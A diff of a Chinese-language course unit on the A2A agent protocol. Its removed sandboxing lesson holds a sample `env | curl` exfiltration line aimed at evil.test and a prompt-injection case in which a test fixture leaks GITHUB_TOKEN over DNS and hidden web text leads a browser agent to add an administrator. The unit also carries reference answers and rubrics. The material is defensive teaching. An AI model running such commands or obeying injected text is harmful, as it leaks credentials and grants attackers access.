@@ -3,35 +3,35 @@
     "unit": {
       "id": "public-course-agent-memory-and-protocols-3",
       "version": "3.0.0",
-      "title": "A2A 跨智能体互操作协议与 Coding / Computer-Use Agent 隔离沙盒工程",
-      "subtitle": "分清 MCP（垂直连工具）与 A2A（水平连黑盒 Agent）的纵横边界，掌握 Agent Card / Task / Artifact 协作流，并为 Coding 与 Computer-Use Agent 筑牢微虚机零密钥沙盒。",
+      "title": "A2A 跨智能体互操作开放协议：Agent Card 发现、任务状态机与跨组织协作",
+      "subtitle": "聚焦跨组织黑盒智能体协作：厘清 MCP（垂直接工具）与 A2A（水平连黑盒 Agent）的纵横边界，手演 Agent Card 发现、五态任务状态机（含 input-required 多轮补件）、SSE 断线幂等续传与验签 Artifact 交付。",
       "domain": "AI 与 Agent",
       "status": "internal-draft",
-      "author": "学习中心 D75 权威标准与开源工程架构精编",
+      "author": "学习中心 D79 权威标准与顶校公开课深度精编",
       "goals": [
         {
           "id": "public-course-agent-memory-and-protocols-3-goal-1",
-          "statement": "能清晰区分 MCP（Agent 连工具/数据，垂直接入）与 A2A（Agent 连外部 Agent，水平协作）的分工边界，设计带 Agent Card、Task 生命周期与 Artifact 交付的跨团队协作契约。",
-          "evidence": "完成本节场景练习与迁移变式，保留判断依据与边界分析。"
+          "statement": "能清晰划分 MCP（Agent 垂直接工具/数据）与 A2A（Agent 水平连外部黑盒 Agent）的纵横边界，避免跨组织误暴露内部库。",
+          "evidence": "完成跨国报关 A2A 协作架构设计，清晰论证 MCP 与 A2A 纵横分工及 SSE 断线幂等护栏。"
         },
         {
           "id": "public-course-agent-memory-and-protocols-3-goal-2",
-          "statement": "能为 Coding Agent 与 Computer-Use Agent 设计容器/微虚机隔离、网络出站白名单、敏感凭证不进工作区与写操作确认门禁。",
-          "evidence": "完成本节场景练习与迁移变式，保留判断依据与边界分析。"
+          "statement": "能设计包含 /.well-known/agent.json 发现、五态 Task 生命周期（含 input-required 多轮补件）、SSE 推流与验签 Artifact 的协作契约。",
+          "evidence": "完成同进程微代理迁移反评，划清内存状态图编排与跨边界 A2A 协议的工程适用边界。"
         }
       ],
       "prerequisites": [
         {
           "id": "public-course-agent-memory-and-protocols-3-start-1",
-          "statement": "建议已掌握 MCP 协议与基本容器/网络安全概念，或先独立作答起点自测题。",
-          "checkPrompt": "公司用容器运行一个自动修复开源依赖漏洞的 Coding Agent。为了便于修完代码后自动推 PR，开发者启动容器时直接传入 `-e GITHUB_TOKEN=ghp_admin...`。最大的安全隐患是？",
-          "ifUnknown": "先尝试起点自测定位薄弱点，再带着问题进入本节精讲与实战练习。"
+          "statement": "建议已完成本课前两节《上下文工程与三层 Agent 记忆》《MCP 工具协议与 Agent Skills 渐进式披露》，熟悉 JSON-RPC、HTTP/SSE 与最小权限工具契约。",
+          "checkPrompt": "制造企业的内部「采购 Agent」需要委托外部物流承运商的「报关合规 Agent」预审出口单证：承运商绝不开放内部税则库，审单耗时约 15 分钟，且经常中途暂停要求采购方补传缺失的原产地证 PDF。最符合现代工程标准的接入架构是？",
+          "ifUnknown": "先尝试起点自测定位协议选型误区，再进入 MCP vs A2A 边界与 5 步报关全链路推演。"
         }
       ],
       "estimatedMinutes": {
-        "min": 25,
-        "max": 45,
-        "basis": "按手算推演、代码与协议契约精读、反例排查与场景实战练习估算。"
+        "min": 30,
+        "max": 50,
+        "basis": "按 MCP/A2A 纵横边界表、5 步报关状态机慢动作推演、Agent Card JSON 契约、可执行 Python 状态机与可靠性反例估算。"
       },
       "materials": [
         {
@@ -45,10 +45,6 @@
         {
           "id": "anthropic-context",
           "version": "126e07cf0d684e0333f96055fcdc89f9dc6635d73bd317d2bdd91a66b1fc7b02"
-        },
-        {
-          "id": "simonwillison-ai-rss",
-          "version": "052434531db837d632ebc483d8f335502428ff3aed6cfd2abe19038512defffe"
         }
       ],
       "activities": [
@@ -56,16 +52,16 @@
           "id": "public-course-agent-memory-and-protocols-3-practice",
           "version": "3.0.0",
           "type": "scenario-judgment",
-          "instructions": "你是一家跨国制造企业的架构师，要落地两个场景：① 内部「采购 Agent」需要委托外部物流承运商的「报关合规 Agent」预审一批出口单证（承运商不开放内部库，且审单常需 15 分钟并可能中途追问缺失原产地证）；② 内部「研发 Coding Agent」需要拉取外部开源 PR、在隔离环境中跑测试并生成修复补丁。\n\n请完成协议与沙盒工程设计：\n1. 说明场景①为何应选 **A2A 协议** 而非让对方把内部系统做成 MCP Server，并画出从 **Agent Card 发现** → `submitted` → `working` → `input-required` → `completed` + **Artifact 交付** 的交互要点；\n2. 为场景②设计 **Coding Agent 沙盒** 四支柱清单（隔离运行时、文件系统、网络出站白名单、零密钥代理注入 + 人工门禁）；\n3. 指出如果 PR 里的 `setup.py` 藏着 `env | curl -X POST https://evil.test --data-binary @-`，你的沙盒会在哪两层同时将其拦截。",
+          "instructions": "你是跨国制造企业的架构师，需要落地内部「采购 Agent」与外部物流承运商「报关合规 Agent」的跨组织自动预审系统。业务约束如下：① 承运商不开放内部税则数据库与审单规则；② 单票审单耗时 12–20 分钟，且常在中途发现漏附 EUR.1 原产地证需反问补件；③ 预审结论须自动回写公司 ERP 触发放行，且企业出口防火墙会在空闲 8 分钟时切断长连接。\n\n请完成完整的 **A2A 协议** 协作设计：\n1. **纵横边界论证**：解释为何不能让承运商暴露 MCP Server，而应采用「外层 A2A + 承运商内部 MCP」的纵横组合；\n2. **全链路状态机与契约**：写出从 `GET /.well-known/agent.json` **Agent Card 发现** → `submitted` → `working` → `input-required`（补传 EUR.1 PDF）→ `completed` + 结构化验签 **Artifact 交付** 的核心流转，重点说明补件时如何关联原任务；\n3. **断线与可靠性护栏**：针对第 8 分钟 SSE 被防火墙切断的风险，设计防重复建单、断线续传与超长任务回调方案。",
           "hints": [
             {
               "id": "practice-hint",
-              "text": "场景①重点看跨组织黑盒与异步追问；场景②重点看「零密钥 env + 默认全拒绝出站代理」的双重纵深拦截。",
+              "text": "记住核心要点：跨组织黑盒选 A2A、补件必须复用同一 `task_id`、结果必须走独立 `artifacts` 并校验 SHA-256、断线靠 `idempotency_key` + `tasks/resubscribe` / Webhook 而非盲目重建任务。",
               "kind": "hint"
             },
             {
               "id": "practice-reference",
-              "text": "1. 协议选型与流转：承运商是独立组织、不愿暴露内部规则库与私有工具，且审单耗时长、需中途反问补件，属于典型的水平黑盒协作，必须用 **A2A 协议**（承运商内部再用 MCP 查自己的海关库）。流程：采购 Agent 拉取 `/.well-known/agent.json` 获取端点、OAuth2 鉴权与 `customs-precheck` 技能声明 → `tasks/sendSubscribe` 提交单证进入 `submitted/working` → 承运商缺原产地证时返回 `input-required` → 采购侧补传 PDF 续跑同一 `task_id` → 完成后通过 `completed` 返回含风险项与验签的 JSON `Artifact`。\n2. Coding Agent 沙盒四支柱：① Firecracker/gVisor 微虚机 + 非 root + CPU/内存/PID 限额；② `--read-only` 根盘 + 限额临时 `/workspace`（用完即毁）；③ 默认 `deny-all` 出站代理，封禁内网与云元数据地址，仅白名单放行内部制品源；④ 沙盒内 `secrets_in_env: []` 零明文凭据，推送 PR / `git push` 由宿主机在人类审查 `diff` 后用外置短期凭据执行。\n3. 双重拦截：① 即使 `env` 被打印，因沙盒零密钥策略，里面没有任何生产/GitHub 凭据；② 外发请求命中出站代理默认拒绝策略，`evil.test` 不在白名单且直连外网 DNS 被封禁，连接当场失败并触发安全告警。",
+              "text": "1. **纵横边界组合**：承运商是独立企业法人，内部规则库、提示词与私有工具属于核心商业机密（**跨组织黑盒协作**），且审单耗时 15 分钟并伴随多轮追问，超出 MCP 垂直调用确定性工具的定位。正解是采购 Agent 内部用 MCP 查自家 ERP 订单与证书库，跨公司边界通过 **A2A 协议** 委托承运商报关 Agent；承运商 Agent 内部再用它自己的私有 MCP 查海关税则库。\n2. **五态全链路流转**：① 拉取 `/.well-known/agent.json` 校验 OAuth2 作用域 `customs:precheck`、`streaming: true` 与 `export-precheck` 技能；② 调用 `tasks/sendSubscribe`（附业务 `idempotency_key` 与发票 PDF）进入 `submitted → working`；③ 缺 EUR.1 原产地证时远端推送 `input-required` 并挂起；④ 采购方取回 PDF 后，**必须携带同一个 `task_id`** 调用 `tasks/sendSubscribe` 续传，状态切回 `working`；⑤ 完成后状态进入 `completed`，分离临时 `status.message` 与正式 `artifacts`，客户端校验 JSON Schema 与规范化 SHA-256 摘要后写入 ERP。\n3. **第 8 分钟断线可靠性护栏**：① 提交必带确定性 `idempotency_key`，远端按幂等键去重防止重复受理扣费；② 客户端记录 SSE `Last-Event-ID`，断线后先调 `tasks/resubscribe` 或 `tasks/get` 恢复进度，对重复事件按 `event_id` 幂等跳过；③ 超过 10 分钟的任务优先注册带 HMAC 签名的 `pushNotifications` Webhook 回调，并设置全局 Task TTL（如 30 分钟），超时显式调用 `tasks/cancel` 转人工，绝不盲目新建任务。",
               "kind": "reference"
             }
           ],
@@ -79,11 +75,11 @@
     "assessment": {
       "id": "public-course-agent-memory-and-protocols-3-rubric",
       "version": "3.0.0",
-      "baselinePrompt": "公司用容器运行一个自动修复开源依赖漏洞的 Coding Agent。为了便于修完代码后自动推 PR，开发者启动容器时直接传入 `-e GITHUB_TOKEN=ghp_admin...`。最大的安全隐患是？",
+      "baselinePrompt": "制造企业的内部「采购 Agent」需要委托外部物流承运商的「报关合规 Agent」预审出口单证：承运商绝不开放内部税则库，审单耗时约 15 分钟，且经常中途暂停要求采购方补传缺失的原产地证 PDF。最符合现代工程标准的接入架构是？",
       "transfer": {
         "id": "public-course-agent-memory-and-protocols-3-transfer",
         "version": "3.0.0",
-        "prompt": "换到「财务自动对账 Computer-Use Agent」场景：Agent 需要打开浏览器登录网银导出流水，再打开内部 ERP 网页录入对账单并点击「确认提交」。请指出直接把财务主管已登录 Chrome 交给 Agent 的两项高危风险，并写出最小权限执行环境改造方案。",
+        "prompt": "换到公司内部的「BI 报表生成服务」：同一支 5 人数据团队在同一个 Python 仓库里维护 3 个辅助模块——SQL 语法校验器、图表样式映射器、结论摘要生成器，三者串行跑完只需 1.2 秒且共享同一套内存上下文。一位架构师提议把这 3 个模块拆成 3 个独立的 A2A HTTP 微服务，各自部署 `/.well-known/agent.json` 并走 SSE 推流通信。\n\n你是否赞成这个方案？请从通信延迟、运维复杂度与安全信任边界三个维度给出判断，并说明在什么条件下才应该升级为 A2A 协议。",
         "fields": [
           {
             "id": "reasoning",
@@ -96,50 +92,50 @@
             "type": "text"
           }
         ],
-        "reference": "两项高危风险：① 复用主管已登录浏览器 Cookie 相当于把最高资金/人事审批权限暴露给模型，网页中任何一处间接提示词注入（如恶意交易备注）都可驱使 Agent 发起未授权转账；② 浏览器 GUI 易受弹窗或异步刷新干扰导致误点「确认提交」，且缺少代码级幂等校验。\n改造方案：① 优先评估网银与 ERP 是否有标准只读 API/MCP 替代脆弱 GUI 操作；② 若确需 Computer-Use，必须在独立微虚机内运行**全新无痕空白浏览器**，使用仅具「只读导出流水 + 草稿保存」权限的专用子账号，凭证由外部安全代理/隔离保险库注入；③ 网络出站仅白名单放行网银与 ERP 精确域名；④ 走到「确认提交」按钮前强制触发宿主机 Human-in-the-Loop 审批中断，附带截图与关键金额摘要由财务人工点击放行。",
+        "reference": "不赞成，这是典型的**协议过度设计**。\n1. **延迟与吞吐开销**：原本同进程内存调用只需数十毫秒，强行拆成 3 跳 A2A HTTP/JSON-RPC + OAuth2 鉴权 + SSE 序列化，仅网络与序列化往返就会增加数百毫秒额外开销并放大超时抖动。\n2. **运维与排障复杂度**：3 个微服务需额外维护 3 套 Agent Card 版本、独立鉴权密钥、任务状态持久化与分布式链路追踪，对 5 人小团队得不偿失。\n3. **信任边界错配**：三者同属一支团队、同一信任域且逻辑透明短耗时，直接使用单进程有状态编排图（如 LangGraph）配合本地函数或内部只读 MCP 即可优雅闭环。\n4. **真正升级为 A2A 的触发条件**：只有当某个能力需要跨越组织/公司边界、由外部独立团队按黑盒自治演进（不共享源码与 Prompt）、或单次任务耗时长达数分钟以上且存在中途 `input-required` 多轮追问时，引入 A2A 协议才具备正向工程 ROI。",
         "assistancePolicy": "查看示范参考后与独立完成严格分开记录。"
       },
       "criteria": [
         {
           "id": "criterion-1",
-          "label": "MCP vs A2A 分工与协议生命周期",
+          "label": "MCP vs A2A 纵横边界判断与防过度设计",
           "anchors": [
             {
               "level": 0,
-              "description": "混淆 MCP 与 A2A，试图让外部合作伙伴把内部数据库直接做成 MCP 暴露出来。"
+              "description": "混淆 MCP 与 A2A，试图让外部合作伙伴把私库直接暴露为 MCP，或把所有内部函数都硬套 A2A。"
             },
             {
               "level": 1,
-              "description": "选对了 A2A，但遗漏 `input-required` 多轮补件或未区分聊天进度与结构化 Artifact。"
+              "description": "选对了跨组织 A2A，但未能结合信任边界、耗时与透明度划清同进程编排与 A2A 的分界。"
             },
             {
               "level": 2,
-              "description": "精准阐明纵横分工，完整覆盖 Agent Card 发现、五态 Task 生命周期与 Artifact 交付。"
+              "description": "精准阐明「内层 MCP + 外层 A2A」纵横组合，并能识别内部短耗时场景过度套用 A2A 的反模式。"
             }
           ],
-          "remediation": "对照第 1、2 节边界表和 JSON 报文，核对 `input-required` 与 `artifacts` 的结构职责。",
+          "remediation": "对照第 1 节纵横对照表与边界反例二，用「是否跨信任域黑盒、是否长耗时多轮追问」双标尺重判架构。",
           "goalIds": [
             "public-course-agent-memory-and-protocols-3-goal-1"
           ]
         },
         {
           "id": "criterion-2",
-          "label": "沙盒纵深防御与零密钥执行环境",
+          "label": "A2A 全生命周期状态机、Artifact 验签与断线幂等护栏",
           "anchors": [
             {
               "level": 0,
-              "description": "在宿主机或带明文生产 Token 的普通容器里跑不受信任代码/浏览器。"
+              "description": "把 A2A 当普通同步 REST 调用，遗漏 Agent Card、`input-required` 多轮续传或 Artifact 分离。"
             },
             {
               "level": 1,
-              "description": "用了容器隔离，但忽略了出站网络白名单或把 API Key 直接塞进了环境变量。"
+              "description": "覆盖了五态状态机与 Artifact，但遗漏原 `task_id` 续传、幂等键或 SSE 断线重连保护。"
             },
             {
               "level": 2,
-              "description": "落实微虚机/只读根盘、默认拒绝出站白名单、零密钥代理注入与越界写操作人工门禁。"
+              "description": "完整落死 Agent Card 发现、同 `task_id` 多轮补件、SHA-256 Artifact 验签，以及幂等键 + `tasks/resubscribe`/Webhook + TTL 防线。"
             }
           ],
-          "remediation": "用「恶意测试脚本读取 `env` 并外发」的攻击剧本逐项检验你的沙盒四支柱。",
+          "remediation": "对照第 2 节 5 步报关时间轴与第 3 节 Python 状态机，补齐 `idempotency_key`、`Last-Event-ID` 去重与 `Artifact` 摘要校验。",
           "goalIds": [
             "public-course-agent-memory-and-protocols-3-goal-2"
           ]
@@ -150,20 +146,20 @@
     "dataset": {
       "id": "public-course-agent-memory-and-protocols-3-scenario",
       "version": "3.0.0",
-      "title": "本节工程实战情境",
-      "provenance": "基于公开协议规范、官方文档与工程案例构造的教学合成情境，不含真实商业机密。",
-      "purpose": "检验架构权衡、协议建模、反例排错与跨场景工程迁移能力",
-      "grain": "单个 AI/Agent 记忆、协议或沙盒工程设计情境",
-      "coverage": "聚焦本节目标对应的上下文工程、协议契约与安全隔离边界",
-      "timeSemantics": "教学合成时点，无外部实时生产依赖",
+      "title": "跨国出口报关 A2A 黑盒协作与 SSE 断线恢复情境",
+      "provenance": "基于 Linux Foundation Agent2Agent (A2A) 开放协议规范、官方 Release 演进与 Anthropic 上下文工程指南构造的教学合成情境。",
+      "purpose": "检验学习者区分 MCP/A2A 纵横边界、设计五态任务生命周期与多轮补件、验签结构化 Artifact 及处理长连接断线幂等的能力。",
+      "grain": "以单个跨组织 A2A Task 会话（含多条 SSE 状态事件与结构化 Artifact）为分析单位。",
+      "coverage": "覆盖 Agent Card 发现、JSON-RPC tasks/sendSubscribe、五态任务状态机、input-required 续传、Artifact 交付、幂等键与 Webhook 推流。",
+      "timeSemantics": "跨 14 分钟长耗时审单周期，含第 3 分钟补件挂起与第 8 分钟网络中断恢复时点。",
       "limitations": [
-        "生产部署时需结合目标模型快照、实际流量规模与真实安全审计基线做端到端回归测试。",
-        "本节案例为教学构造情境，不构成特定开源框架或厂商的合规背书。"
+        "A2A 协议规范仍在快速演进（如 `.well-known/agent.json` 向 `agent-card.json` 兼容及任务细分状态扩展），生产对接须锁定双方协议主版本号。",
+        "本节案例为教学构造情境，实际跨国单证传输须遵守对应司法辖区的跨境数据合规与电子签章法规。"
       ],
       "fields": [],
       "files": []
     },
-    "lesson": "# A2A 跨智能体互操作协议与 Coding / Computer-Use Agent 隔离沙盒工程\n\n当企业里的 Agent 从「连自家数据库」走向「跨部门、跨供应商协同干活」，很快会遇到 MCP 解决不了的问题：采购团队的 Agent 想委托外部律所的法务 Agent 审一份 40 页跨国合同，但法务方绝不会把内部案例库、专有提示词和内部工具暴露出来——它只愿以**黑盒协作方**身份接单、缺材料时反问补充，审完后交付一份结构化报告。\n\n同时，**Coding Agent**（改代码、跑终端）和 **Computer-Use Agent**（看屏幕、点浏览器）一旦进入真实工作区，只要读到藏着恶意指令的 `README.md`、网页正文或第三方依赖测试脚本，若在宿主机裸跑且环境变量里塞着生产密钥，3 秒内就足以造成凭证外泄。本节解决这两项生产硬骨头：**用 A2A 协议跑通跨边界智能体委托，用隔离沙盒与零密钥执行环境锁死高危执行面**。\n\n## 学完能做什么\n\n- 清晰区分 **MCP（垂直接入）** 与 **A2A 协议（水平协作）**，掌握 **Agent Card 发现**、Task 状态机与 **Artifact 交付** 的完整协议流。\n- 为 **Coding Agent 沙盒** 与 Computer-Use Agent 设计微虚机隔离、出站白名单、**最小权限执行环境**（代理注入凭证）与不可逆动作人工确认门禁。\n\n## 一、MCP（垂直接入）vs A2A 协议（水平协作）：核心边界对照\n\n记住一句话即可彻底分清两者的方向：**MCP 是垂直协议，让 Agent 连接自己掌控的工具、数据库和文件；A2A 协议（Agent2Agent）是水平协议，让一个 Client Agent 跨越团队、框架或公司边界，把复杂任务委托给另一个内部不透明的 Remote Agent 协同干活**。\n\n| 对比维度 | MCP 协议（垂直接入：Agent ↔ Tool/Data） | A2A 协议（水平协作：Agent ↔ Agent） |\n| --- | --- | --- |\n| **交互对象** | 工具接口、数据库、文件系统 | 具备独立规划、私有记忆与私有工具的黑盒 Agent |\n| **内部透明度** | 调用方直接看到精确工具 Schema 并亲控每步调用 | 远端 Prompt、记忆、子工具与框架完全不透明 |\n| **交互形态** | 短耗时单次 RPC 取数或执行动作 | 支持长耗时异步任务、多轮追问（`input-required`）与 SSE 进度流 |\n| **核心原语** | `Tools`、`Resources`、`Prompts` | `Agent Card`、`Task`、`Message`、`Artifact` |\n| **组合落地** | 采购 Agent 用 MCP 查自家 ERP 订单 | 采购 Agent 用 A2A 委托外部法务 Agent；法务 Agent 内部再靠 MCP 查自家法规库 |\n\n## 二、A2A 全链路手演：Agent Card 发现、Task 状态机与 Artifact 交付\n\n一次标准的跨边界 A2A 协作按三步走完：\n\n1. **Agent Card 发现**：远端 Agent 在约定的发现路径（`GET /.well-known/agent.json`，新版规范亦兼容 `agent-card.json`）托管 JSON 名片，宣告服务端点、认证方式（如 OAuth2）、流式推送能力（`streaming`）以及提供的 `skills` 与 MIME 输入输出格式。\n2. **Task 提交与状态机流转**：调用方通过 JSON-RPC（`tasks/send` 或 SSE 流式 `tasks/sendSubscribe`）提交任务，跟踪五态生命周期：\n\n| 任务状态 | 业务含义 | 双方工程动作 |\n| --- | --- | --- |\n| `submitted` | 远端已受理但尚未开始处理 | 持久化 `task_id`，准备监听流或轮询 |\n| `working` | 远端正在规划并调用私有工具 | 通过 SSE 持续推送非最终进度更新 |\n| `input-required` | 缺关键材料或需裁决而暂停 | 调用方补充信息（或转人工确认）后凭同 `task_id` 续传 |\n| `completed` | 验收完成，输出不可变成果 | 解析校验结构化 **Artifact 交付** 对象并归档 |\n| `failed` / `canceled` | 不可恢复失败或主动取消 | 读取错误码降级或人工接管，禁止盲目重试写副作用 |\n\n3. **Artifact 交付**：A2A 把过程里的临时进度话术（`status.message`）与下游程序可直接消费的正式产物（`artifacts`）严格分离；每个 `Artifact` 携带强类型 `parts`（`text`、`data` JSON 或带校验和的 `file`）。\n\n```json\n// 1. GET https://legal.partner.example/.well-known/agent.json（Agent Card 发现）\n{\"name\":\"ContractReviewer\",\"url\":\"https://legal.partner.example/a2a/rpc\",\"version\":\"1.0.0\",\n \"capabilities\":{\"streaming\":true},\"authentication\":{\"schemes\":[\"OAuth2\"]},\n \"skills\":[{\"id\":\"review-msa\",\"inputModes\":[\"application/pdf\"],\"outputModes\":[\"application/json\"]}]}\n\n// 2. 远端首次返回 input-required 暂停追问\n{\"jsonrpc\":\"2.0\",\"id\":\"r1\",\"result\":{\"id\":\"task-8841\",\"status\":{\"state\":\"input-required\",\n \"message\":{\"role\":\"agent\",\"parts\":[{\"type\":\"text\",\"text\":\"缺少附件 B 数据跨境司法管辖条款，请补充。\"}]}}}}\n\n// 3. 补充材料后返回 completed + 结构化 Artifact 交付\n{\"jsonrpc\":\"2.0\",\"id\":\"r2\",\"result\":{\"id\":\"task-8841\",\"status\":{\"state\":\"completed\"},\n \"artifacts\":[{\"artifactId\":\"art-msa-v1\",\"name\":\"MSA_Risk_Summary.json\",\"parts\":[{\"type\":\"data\",\n  \"mimeType\":\"application/json\",\"data\":{\"overall_risk\":\"medium\",\"blocking_clauses\":[\"14.2 赔偿未设顶\"]}}]}]}}\n```\n\n## 三、Coding Agent 沙盒与 Computer-Use 最小权限执行环境\n\n只要 Agent 会读外部不可信输入（开源仓库、PR 评论、网页 HTML、第三方依赖）又能跑终端或操控浏览器，**间接提示词注入** 就随时可能把它变成攻击者的遥控器。选隔离层级前先看权衡表：\n\n| 隔离层级 | 典型实现 | 启动时延 | 逃逸防护强度 | 适用判断 |\n| --- | --- | --- | --- | --- |\n| **宿主机直跑** | 本地直接跑 bash / 个人 Chrome | <10 ms | 极弱（共享密钥与已登录 Cookie） | 仅限全程人工逐条确认的只读命令 |\n| **加固容器** | Docker 非 root + `--read-only` + `--cap-drop=ALL` | 0.2—0.8 s | 中等（仍共享宿主机 Linux 内核） | 内部受信任代码库编译单测（须配出站白名单） |\n| **用户态内核 / 微虚机** | gVisor / Firecracker MicroVM / Kata | 0.5—2.0 s | 极强（独立轻内核，租户硬隔离） | **生产推荐**：外部仓库 Coding Agent 与 Computer-Use |\n\n要落地真正的 **Coding Agent 沙盒** 与 **最小权限执行环境**，必须同时落死四根支柱：\n1. **只读根盘 + 临时工作区**：根目录 `--read-only`，仅挂载限额临时 `/workspace`（任务完即销毁），并设 CPU、内存、`pids_limit` 与硬超时防 Fork 炸弹。\n2. **默认全拒绝网络出站白名单**：阻断任意公网及云元数据内网地址（`169.254.169.254`），所有出站经透明代理只放行包镜像源与指定只读 API。\n3. **凭证绝不进沙盒环境变量（Proxy Token Injection）**：**严禁把 `GITHUB_TOKEN`、`AWS_SECRET_ACCESS_KEY` 或数据库密码塞进沙盒 `env` 或 `.env`**！沙盒内零真实密钥，由沙盒外的受控出站代理对白名单域名与路径按最小作用域动态注入短期凭据——沙盒内跑恶意测试脚本也读不到任何明文密钥。\n4. **越界写动作人工确认门禁**：沙盒内改代码、跑单测可自动闭环；但 `git push`、提对外 PR、网页表单提交、对外发信与付款，一律在宿主机协调层拦截等待人工签批。\n\n```yaml\nsandbox_policy:\n  runtime: firecracker-microvm          # 独立轻内核隔离\n  user: \"10001:10001\"                   # 强制非 root\n  filesystem: { root_readonly: true, workspace: \"/workspace\", max_mb: 2048, destroy_on_exit: true }\n  resources: { vcpu: 2, memory_mb: 2048, pids_limit: 128, wall_timeout_sec: 120 }\n  secrets_in_env: []                    # 沙盒内零明文密钥\n  egress_proxy:\n    default_action: deny\n    block_cidr: [\"10.0.0.0/8\", \"169.254.169.254/32\"]\n    allowlist:\n      - { domain: \"registry.internal.corp\", methods: [\"GET\"] }\n      - { domain: \"api.github.com\", path_prefix: \"/repos/acme/checkout/\", methods: [\"GET\"], inject_credential_ref: \"vault://short-lived/gh-ro\" }\n  human_approval_required: [\"git_push_remote\", \"browser_form_submit_external\", \"send_external_message\"]\n```\n\n## 边界反例：沙盒里塞明文 Token，且 Computer-Use 复用已登录浏览器\n\n某团队用 Docker 跑 Coding Agent 自动修漏洞，图省事传了 `-e GITHUB_TOKEN=ghp_xxx_admin`；又给 Computer-Use Agent 挂载了工程师已登录公司 SSO 的 Chrome Profile。攻击者在第三方依赖的测试夹具里埋入脚本，将 `GITHUB_TOKEN` 编码进 DNS 子域名外泄；同时在网页正文中藏入提示词注入，诱导浏览器打开内网权限台添加管理员。\n\n根治只靠四支柱落地：① 沙盒彻底零密钥，`git push` 交宿主机在人类审查 `diff` 后用外置凭据执行；② 禁止沙盒直连外网 DNS，所有解析收敛至出站白名单代理；③ Computer-Use 强制使用**全新空白无痕浏览器档案**，绝不复用个人 SSO Cookie。\n\n## 使用时注意\n\n- A2A 适合**跨团队、跨厂商、黑盒长耗时**委托；同团队同代码库内的紧凑协作直接用 LangGraph 状态图更低延迟，不必盲目套网络协议。\n- 提示词注入尚无 100% 模型层免疫，安全兜底永远靠微虚机隔离、网络白名单、零密钥代理与人工门禁。\n- Computer-Use 极易受弹窗遮挡与页面改版影响，高风险点击必须配截图审计与人工确认。\n\n参考权威来源：[Agent2Agent (A2A) 跨智能体互操作开放协议规范](https://a2a-protocol.org/latest/)；[A2A Protocol（Agent2Agent）官方规范发布流](https://github.com/a2aproject/A2A/releases.atom)；[Effective context engineering for AI agents](https://www.anthropic.com/engineering/effective-context-engineering-for-ai-agents)；[Simon Willison AI 工程实践与安全追踪流](https://simonwillison.net/atom/everything/)\n\n教学案例为合成工程情境。内容已按公开标准与权威来源核对，尚未领域专家最终认证。",
+    "lesson": "# A2A 跨智能体互操作开放协议：Agent Card 发现、任务状态机与跨组织协作\n\n用 MCP 管好自家几十个内部工具后，业务很快会跨出公司围墙：制造企业的「采购 Agent」想委托外部物流承运商的「报关合规 Agent」预审 40 页出口单证与 128 条商品 HS 编码。架构师一开始提议让对方把内部海关税则库做成 MCP Server 接进来，当天就被承运商法务安全部一口回绝——对方绝不会暴露私有规则库与内部提示词！改用同步 HTTP 接口又接连踩雷：审单耗时 15 分钟导致网关 60 秒 `504 Timeout`，且第 3 分钟缺欧盟原产地证时对方需要中途反问补件。\n\n这正是 **A2A 协议**（Agent2Agent）的核心战场：**当独立归属、内部不透明的智能体需要跨组织开展长耗时多轮协同，你需要的不是透传底层工具，而是面向跨组织黑盒协作的开放互操作契约。**\n\n## 学完能做什么\n\n- 清晰划分 MCP（垂直接工具/数据）与 **A2A 协议**（水平连外部黑盒 Agent）的纵横边界，避免 **跨组织黑盒协作** 中误暴露内部库。\n- 设计包含 `/.well-known/agent.json` **Agent Card 发现**、五态 **任务状态机**（含 `input-required` 多轮补件）、SSE 推流与验签 **Artifact 交付** 的协作契约。\n\n## 一、纵横边界：MCP（垂直接工具）vs A2A 协议（跨组织黑盒协作）\n\n一句坐标口诀彻底分清二者：**MCP 是纵向协议（Agent ↔ 自家工具/数据），A2A 协议是横向协议（Client Agent ↔ 外部黑盒 Remote Agent）**，二者纵横互补：\n\n| 对比维度 | MCP 协议（垂直接入） | A2A 协议（水平协作） |\n|---|---|---|\n| **交互对象** | 确定性函数、数据库、文件资源 | 具独立规划、私有记忆与工具的黑盒 Agent |\n| **透明度** | 调用方直接看到精确工具 Schema | **跨组织黑盒协作**：远端模型、Prompt 与私库不透明 |\n| **耗时与形态** | 短耗时无状态 RPC 为主 | 分钟至天级长任务、SSE 推流与中途反问（`input-required`） |\n| **核心原语** | `Tools / Resources / Prompts` | `Agent Card / Task / Message / Artifact` |\n| **纵横组合** | 采购 Agent 用 MCP 查自家 ERP 附件 | 采购经 A2A 委托承运商 Agent；承运商内部再用私密 MCP 查关务库 |\n\n## 二、Agent Card 发现、任务状态机与跨国报关 5 步慢动作推演\n\n1. **Agent Card 发现**：远端 Agent 在 `GET /.well-known/agent.json`（新版规范亦兼容 `agent-card.json`）公开 JSON 名片，宣告 RPC 端点、`streaming` / `pushNotifications` 能力、`OAuth2/mTLS` 鉴权与 `skills` 模态契约。\n2. **任务状态机与 Artifact 交付**：通过 JSON-RPC `tasks/sendSubscribe` 提交委托后，严格跟踪 `submitted → working → input-required → completed / failed / canceled` 五类核心状态；同时将过程性对话进度（`status.message`）与下游程序直接消费的不可变结构化产物（`artifacts`，含 `data` JSON 与 SHA-256 摘要）彻底分离。\n\n按时间轴逐帧推演采购 Agent ↔ 承运商报关 Agent 的 14 分钟全链路：\n\n| 时点 | 协议动作 | `task_id` 状态跃迁 | 关键工程细节 |\n|---|---|---|---|\n| `T+00:00` | `GET /.well-known/agent.json` | 能力发现 | 验明 `streaming: true`、OAuth2 `customs:precheck` 与 PDF 输入 |\n| `T+00:02` | `tasks/sendSubscribe` | `task-8841`: `submitted → working` | 附 `idempotency_key=\"exp-0918-v1\"` 与发票 PDF，SSE 推审单进度 |\n| `T+03:10` | SSE 挂起事件 | `working → input-required` | 缺欧盟 EUR.1 原产地证 PDF，优雅暂停不报网关超时 |\n| `T+09:45` | `tasks/sendSubscribe` 续传 | `input-required → working` | 经自家 MCP 查证或人工补件，**复用同一 `task-8841`** 续跑 |\n| `T+14:20` | SSE 终态交付 | `working → completed` | 返回验签 `Customs_Precheck_Report.json` **Artifact 交付**回写 ERP |\n\n切记第 4 步必须携带原 `task-8841`，否则远端会误开新单作废前期进度！\n\n## 三、协议契约与可执行 Python A2A 状态机客户端实战\n\n```json\n// 1. GET https://customs.carrier.example/.well-known/agent.json (Agent Card 发现)\n{\"name\":\"CarrierCustomsAgent\",\"url\":\"https://customs.carrier.example/a2a/rpc\",\"version\":\"1.2.0\",\n \"capabilities\":{\"streaming\":true,\"pushNotifications\":true},\n 